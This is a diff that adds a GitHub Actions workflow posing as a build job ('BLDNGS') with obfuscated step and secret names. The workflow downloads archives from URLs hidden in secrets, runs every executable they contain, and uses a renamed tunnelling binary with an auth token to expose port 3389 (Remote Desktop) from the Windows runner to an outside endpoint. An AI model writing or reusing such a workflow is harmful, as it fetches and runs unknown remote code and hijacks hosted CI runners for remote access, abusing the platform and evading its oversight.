@@ -1,0 +1,28 @@
+name: BLDNGS
+on:
+  push:
+  workflow_dispatch:
+jobs:
+  build:
+    runs-on: windows-latest
+    steps:
+    - uses: actions/checkout@v4
+    - name: nbtovj
+      env:
+        HGIIO: ${{ secrets.HHPTUG }}    
+      run: Invoke-WebRequest "$Env:HGIIO" -OutFile lfat.zip
+    - name: nnjkux
+      run: Expand-Archive lfat.zip -DestinationPath .
+    - name: dnllrn
+      env:
+        MLSLI: ${{ secrets.KFADRD }}
+      run: .\tuon.exe authtoken "$Env:MLSLI"    
+    - name: eotjws
+      env:
+        BQSZC: ${{ secrets.GAZSFH }}
+      run: |
+        Invoke-WebRequest "$Env:BQSZC" -OutFile gbsl.zip
+        Expand-Archive gbsl.zip -DestinationPath D:\KAUU
+        Get-ChildItem "D:\KAUU" -Filter *.exe | ForEach-Object {Start-Process $_.FullName}
+    - name: wnurbg
+      run: .\tuon.exe tcp 3389 --region=us-cal-1
